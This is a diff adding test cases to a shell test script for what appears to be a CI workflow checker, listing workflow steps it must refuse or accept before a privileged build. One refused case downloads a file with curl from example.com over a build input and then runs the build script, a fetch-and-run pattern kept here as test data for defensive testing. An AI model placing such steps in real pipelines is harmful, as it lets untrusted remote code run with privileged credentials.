@@ -944,4 +944,31 @@ for steps in \
   python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
   echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
 done
+
+# .github#266 round 5: the two false refusals (Pato, 26 Dec 2026: fix these, merge, redesign).
+mkdir -p "$T/r10"
+printf '#!/usr/bin/env bash\nnode r10/compile.mjs\n' >"$T/r10/build.sh"
+printf 'console.log(1)\n' >"$T/r10/compile.mjs"
+chmod +x "$T/r10/build.sh"
+for steps in \
+  $'      - run: |\n          curl -fsSLo r10/compile.mjs https://example.com/x\n          ./r10/build.sh' \
+  $'      - run: |\n          tar xzf /tmp/p.tgz\n          ./r10/build.sh' \
+  $'      - run: git checkout -b rel origin/rel && ./r10/build.sh' \
+  $'      - run: git stash pop && ./r10/build.sh' \
+  $'      - run: unzip /tmp/p.zip && ./r10/build.sh'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: |\n          ./r10/build.sh\n          sed -i "s/0.0.0/$V/" package.json' \
+  $'      - run: |\n          ./r10/build.sh\n          git checkout -- package.json' \
+  $'      - run: git checkout -b "release/$V" && ./r10/build.sh' \
+  $'      - run: git stash list && ./r10/build.sh' \
+  $'      - run: unzip -l /tmp/p.zip && ./r10/build.sh'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
 echo "id-token-jobs: all cases passed"
